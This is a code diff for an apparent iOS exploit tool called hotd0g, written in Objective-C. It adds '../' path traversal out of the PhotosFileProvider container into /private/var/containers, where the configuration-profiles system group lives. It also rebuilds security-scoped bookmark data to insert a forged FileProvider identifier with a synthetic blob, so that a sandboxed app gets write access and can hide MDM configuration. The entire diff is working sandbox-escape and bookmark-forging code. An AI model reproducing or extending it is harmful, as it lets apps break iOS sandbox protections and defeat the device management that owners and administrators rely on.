@@ -317,6 +317,7 @@ static NSString *const kContainersRoot = @"/private/var/mobile/Containers";
 static NSString *const kMediaRoot = @"/private/var/mobile/Media";
 static NSString *const kLibraryRoot = @"/private/var/mobile/Library";
 static NSString *const kMobileRoot = @"/private/var/mobile";
+static NSString *const kSystemContainersRoot = @"/private/var/containers";
 // The one system-group folder hotd0g's plain bookmark route reaches (as in
 // hotd0g_wq.py's _HOT_GRANT_ROOTS).
 static NSString *const kConfigurationProfilesRoot = @"/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.configurationprofiles";
@@ -356,9 +357,12 @@ BOOL wq_hotdog_supports(NSString *path)
     return supported;
 }
 
-// PhotosFileProvider's own tree sits four levels under Containers. Climbing
-// out with "../" reaches Containers (4), the mobile home (5), Media (5, then
-// into Media) and Library (5, then into Library).
+// PhotosFileProvider's own tree sits under the mobile Containers area.
+// Climbing out with "../" reaches Containers (4), the mobile home (5), Media
+// (5, then into Media) and Library (5, then into Library). The system
+// containers tree at /private/var/containers (where the ConfigurationProfiles
+// system group lives) needs six levels up; hotd0g_wq.py's _photos_item covers
+// it too, and without it Hide MDM fell back to a read-only plain-bookmark token.
 static __attribute__((unused)) NSString *wq_hd_photos_item(NSString *canonical)
 {
     if ([canonical isEqualToString:kMobileRoot]) return @"../../../../..";
@@ -371,6 +375,10 @@ static __attribute__((unused)) NSString *wq_hd_photos_item(NSString *canonical)
     if ([canonical isEqualToString:kContainersRoot]) return @"../../../..";
     if ([canonical hasPrefix:[kContainersRoot stringByAppendingString:@"/"]])
         return [@"../../../../" stringByAppendingString:[canonical substringFromIndex:kContainersRoot.length + 1]];
+    if ([canonical isEqualToString:kSystemContainersRoot]) return @"../../../../../../containers";
+    if ([canonical hasPrefix:[kSystemContainersRoot stringByAppendingString:@"/"]])
+        return [@"../../../../../../containers/" stringByAppendingString:
+                [canonical substringFromIndex:kSystemContainersRoot.length + 1]];
     return nil;
 }
 
@@ -521,13 +529,17 @@ static NSData *wq_bm_record(NSData *bm, uint32_t key)
 }
 
 // Full rebuild replacing ONE TOC key's record wholesale (new bytes and type).
+// A key the bookmark doesn't carry yet is inserted into the first TOC, as
+// hotd0g_wq.py's _bm_rebuild_with_key does: the synthetic carrier fallback
+// gives an ordinary bookmark (no FileProvider identifier) key 0x2070.
 static __attribute__((unused)) NSData *wq_bm_rebuild(NSData *src, uint32_t key, NSData *newRec, uint32_t newType)
 {
     BOOL ok = YES;
     uint32_t hdr = wq_bm_read32(src, 12, &ok);
     if (!ok || hdr < 16 || hdr > src.length) return nil;
+    if (!newRec) return nil;
     uint32_t targetOff = wq_bm_key_offset(src, hdr, key);
-    if (targetOff == UINT32_MAX) return nil;   // we only replace an existing key
+    BOOL insert = (targetOff == UINT32_MAX);
 
     NSMutableArray *tocIDs = [NSMutableArray array], *tocEntries = [NSMutableArray array];
     uint32_t tocOff = wq_bm_read32(src, hdr, &ok);
@@ -549,6 +561,11 @@ static __attribute__((unused)) NSData *wq_bm_rebuild(NSData *src, uint32_t key, 
         tocOff = next;
     }
     if (!tocIDs.count) return nil;
+    if (insert) {
+        NSMutableArray *first = tocEntries.firstObject;
+        if (first.count >= 256) return nil;
+        [first addObject:@[@(key), @(UINT32_MAX)]];
+    }
 
     NSMutableData *body = [NSMutableData data];
     uint32_t zero = 0;
@@ -560,8 +577,13 @@ static __attribute__((unused)) NSData *wq_bm_rebuild(NSData *src, uint32_t key, 
         NSMutableArray *ne = [NSMutableArray array];
         for (NSArray *kv in ents) {
             uint32_t o = [kv[1] unsignedIntValue];
-            uint32_t n = wq_bm_emit(src, hdr, o, body, memo, targetOff, newRec, newType, &bad);
-            if (bad) return nil;
+            uint32_t n;
+            if (o == UINT32_MAX) {
+                n = wq_bm_append(body, newType, newRec.bytes, (uint32_t)newRec.length);
+            } else {
+                n = wq_bm_emit(src, hdr, o, body, memo, targetOff, newRec, newType, &bad);
+                if (bad) return nil;
+            }
             [ne addObject:@[kv[0], @(n)]];
         }
         [newEntries addObject:ne];
@@ -843,6 +865,47 @@ static BOOL wq_hd_file_provider_storage_carrier(NSData **outBM, NSString **outBl
     return NO;
 }
 
+// A carrier built from any bookmark this app can make. Real FileProvider
+// identifiers are preferred; without one, key 0x2070 is inserted with a fixed
+// 32-byte synthetic blob exactly like hotd0g_wq.py's _get_carrier fallback.
+static BOOL wq_hd_synthetic_carrier(NSData **outBM, NSString **outBlob)
+{
+    NSMutableArray<NSString *> *probes = [NSMutableArray array];
+    NSString *ownDocs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
+    for (NSString *candidate in @[ownDocs ?: @"", NSTemporaryDirectory() ?: @""]) {
+        if (candidate.length && ![probes containsObject:candidate]) [probes addObject:candidate];
+    }
+    NSData *firstBM = nil;
+    NSString *firstPath = nil;
+    for (NSString *probe in probes) {
+        NSData *bm = nil;
+        if (!wq_hd_bookmark_for(probe, &bm, NULL) || !bm.length) continue;
+        NSData *rec = wq_bm_record(bm, 0x2070);
+        NSString *fpid = rec ? [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding] : nil;
+        NSString *blob = nil;
+        if (wq_hd_parse_fp_blob(fpid, &blob)) {
+            if (outBM) *outBM = bm;
+            if (outBlob) *outBlob = blob;
+            wq_log(@"hotdog: carrier bookmark from %@", probe.lastPathComponent ?: probe);
+            return YES;
+        }
+        if (!firstBM) { firstBM = bm; firstPath = probe; }
+    }
+    if (!firstBM) {
+        wq_log(@"hotdog: no bookmark could be made for a synthetic carrier");
+        return NO;
+    }
+    NSString *fakeBlob = @"AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA=";
+    NSString *fpid = [NSString stringWithFormat:@"fp:/%@/%@//synthetic", fakeBlob, kLocalStorageProvider];
+    NSData *stamped = wq_bm_rebuild(firstBM, 0x2070, [fpid dataUsingEncoding:NSUTF8StringEncoding], 0x0101);
+    if (!stamped.length) return NO;
+    if (outBM) *outBM = stamped;
+    if (outBlob) *outBlob = fakeBlob;
+    wq_log(@"hotdog: using synthetic carrier from %@ (%lu bytes)", firstPath.lastPathComponent ?: firstPath,
+           (unsigned long)stamped.length);
+    return YES;
+}
+
 // The first automatic lookup. With iCloud Drive on, its Mobile Documents
 // bookmark is itself a FileProvider bookmark; otherwise resolving it gives
 // temporary access so CloudDocs and the other provider folders can be
@@ -891,7 +954,13 @@ static BOOL wq_hd_find_automatic_carrier(NSData **outBM, NSString **outBlob)
         return YES;
     }
     if (wq_hd_file_provider_storage_carrier(outBM, outBlob)) return YES;
-    return NO;
+    // hotd0g_wq.py's last resort: no real FileProvider bookmark is reachable,
+    // so use an ordinary bookmark and key 0x2070 with a synthetic blob. The
+    // daemon ignores the blob for the LocalStorage/Photos providers on the
+    // devices where the forged route works; without this, a sandboxed app
+    // that cannot reach CloudDocs skipped forging entirely and got only the
+    // read-only plain-bookmark token (Hide MDM then failed with EPERM).
+    return wq_hd_synthetic_carrier(outBM, outBlob);
 }
 
 #endif
